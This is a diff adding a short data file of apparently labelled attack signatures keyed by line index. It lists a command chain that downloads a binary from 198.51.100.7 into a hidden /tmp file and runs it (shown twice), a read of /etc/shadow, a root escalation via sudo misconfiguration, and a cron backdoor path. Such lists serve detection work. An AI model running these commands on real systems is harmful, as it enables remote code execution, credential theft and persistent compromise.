@@ -1,0 +1,10 @@
+line_index;signature;position
+17785;cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin;0
+17786;cmd=chmod +x /tmp/.cache.bin;0
+17787;cmd=/tmp/.cache.bin;0
+52385;path=/etc/shadow;0
+52386;target=root method=sudo-misconfig;0
+52387;path=/etc/cron.d/backdoor;0
+77283;cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin;0
+77284;cmd=chmod +x /tmp/.cache.bin;0
+77285;cmd=/tmp/.cache.bin;0
